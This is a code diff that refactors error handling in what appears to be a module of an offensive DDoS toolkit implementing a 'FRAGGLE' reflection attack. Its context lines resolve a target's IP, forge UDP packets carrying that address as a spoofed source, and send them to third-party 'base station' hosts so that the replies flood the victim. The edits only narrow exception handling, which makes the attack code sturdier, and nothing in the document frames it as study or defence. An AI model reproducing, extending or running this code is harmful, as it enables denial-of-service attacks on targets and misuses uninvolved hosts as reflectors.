@@ -33,7 +33,7 @@ def sIP(base_stations): # extract 'base stations'
         try:
             s_zombie_ip = socket.gethostbyname(url.netloc)
             bs[s_zombie] = s_zombie_ip # add to dict of resolved domains
-        except:
+        except (OSError, socket.error, ssl.SSLError):
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -42,7 +42,7 @@ def sIP(base_stations): # extract 'base stations'
                 for rd in a:
                     s_zombie_ip = str(rd)
                 bs[s_zombie] = s_zombie_ip # add to dict of resolved domains
-            except:
+            except Exception:  # was: bare except
                 s_zombie_ip = s_zombie
     else:
         s_zombie_ip = bs.get(s_zombie)
@@ -66,21 +66,21 @@ def fraggleize(ip, sport, rounds):
             IP_p = IP()
             try:
                 IP_p.src = ip # UDP 'broadcast' package carring fraudulent (spoofed) source IP belonging to target (aka FRAGGLE attack)
-            except:
+            except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                 print("[Error] [AI] [FRAGGLE] Imposible to resolve IP from target! -> [Aborting!]\n")
                 break
             try:
                 IP_p.dst = s_zombie_ip
-            except:
+            except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                 print("[Error] [AI] [FRAGGLE] Imposible to resolve IP from 'base station' -> [Aborting!]\n")
                 break
             try:
                 send(IP_p/UDP(), verbose=0)
                 print("[Info] [AI] [FRAGGLE] Redirecting 'base station' ["+str(n)+"] ["+str(s_zombie_ip)+"] -> [RE-FLUXING!]")
                 time.sleep(1) # sleep time required for balanced sucess
-            except:
+            except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                 print("[Error] [AI] [FRAGGLE] Failed to redirect 'base station' ["+str(n)+"] ["+str(s_zombie_ip)+"]")
-    except:
+    except Exception:  # was: bare except
         print("[Error] [AI] [FRAGGLE] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class FRAGGLE(object):
@@ -94,7 +94,7 @@ class FRAGGLE(object):
             sport = 443
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except (OSError, socket.error, ssl.SSLError):
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -103,7 +103,7 @@ class FRAGGLE(object):
                 a = r.resolve(url.netloc, "A") # A record
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:  # was: bare except
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [FRAGGLE] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
